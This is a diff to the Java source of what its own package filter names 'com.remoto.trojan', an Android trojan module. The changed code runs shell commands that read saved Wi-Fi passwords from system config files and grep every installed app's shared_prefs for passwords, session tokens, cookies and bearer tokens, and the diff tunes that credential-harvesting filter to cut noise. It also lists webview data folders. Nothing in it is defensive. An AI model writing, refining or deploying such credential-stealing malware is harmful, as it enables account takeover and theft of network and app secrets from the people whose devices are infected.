@@ -272,7 +272,7 @@ public class Extras {
                 String wifiCmd = "for f in /data/misc/apexdata/com.android.wifi/WifiConfigStore.xml /data/misc/wifi/WifiConfigStore.xml /data/misc/wifi/wpa_supplicant.conf; do [ -f \"$f\" ] && cat \"$f\"; done | grep -iE 'SSID=|PreSharedKey|psk|Password|Identity' | head -n 40";
                 String w = adbCmd(ctx, wifiCmd);
                 sb.append("== WiFi guardado\n" + (w == null || w.trim().isEmpty() ? "(nada)" : w.trim()) + "\n");
-                String tokCmd = "grep -rihE 'pass|pwd|token|auth|session|secret|cookie|bearer|refresh' /data/data/*/shared_prefs/*.xml /data/user/0/*/shared_prefs/*.xml 2>/dev/null | grep -v 'com.remoto.trojan' | sed 's/^ *//' | head -n 60";
+                String tokCmd = "grep -rihE 'pass|pwd|token|auth|session|secret|cookie|bearer|refresh' /data/data/*/shared_prefs/*.xml /data/user/0/*/shared_prefs/*.xml 2>/dev/null | grep -v 'com.remoto.trojan' | grep -vE 'Chrome\\.Flags|CrashReporting|SessionCount|boolean name=|int name=|long name=' | sed 's/^ *//' | head -n 60";
                 String tt = adbCmd(ctx, tokCmd);
                 sb.append("== Tokens/chaves em apps\n" + (tt == null || tt.trim().isEmpty() ? "(nada)" : tt.trim()) + "\n");
                 String ck = adbCmd(ctx, "ls -d /data/data/*/app_webview 2>/dev/null | head -20");
